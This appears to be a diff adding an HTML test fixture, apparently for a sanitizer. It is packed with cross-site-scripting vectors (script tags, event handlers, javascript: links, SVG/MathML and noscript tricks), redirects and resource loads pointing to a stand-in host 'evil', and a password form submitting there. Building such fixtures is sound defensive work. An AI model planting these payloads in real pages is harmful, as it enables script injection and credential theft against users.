@@ -1,0 +1,12 @@
+<!doctype html><html><head><title>t</title><script>alert(1)</script><meta http-equiv="refresh" content="0;url=http://evil"><link rel="stylesheet" href="http://evil/x.css"><style>body{background:url(http://evil/bg)}</style><base href="http://evil/"></head>
+<body onload="alert(2)">
+<h1 onclick="alert(3)">Title</h1><p style="color:red;background:url(http://evil/p)">Para <b>bold</b> <a href="javascript:alert(4)">js link</a> <a href="https://example.com">web link</a></p>
+<iframe src="http://evil"></iframe><object data="x.swf"></object><embed src="x.swf">
+<form action="http://evil"><input name="p" type="password"><button formaction="http://evil">go</button></form>
+<img src="http://evil/track.png"><img src="local.png" onerror="alert(5)"><img src="data:image/png;base64,iVBORw0KGgo=">
+<svg><script>alert(6)</script><a xlink:href="javascript:alert(7)"><text>x</text></a></svg>
+<math><mi xlink:href="javascript:alert(8)">m</mi></math>
+<ul><li>one</li></ul><table><tr><th>h</th><td>d</td></tr></table>
+<noscript><p title="</noscript><img src=x onerror=alert(9)>">mx</p></noscript>
+<a href="vbscript:x">vb</a><div><template><script>alert(10)</script></template></div>
+</body></html>
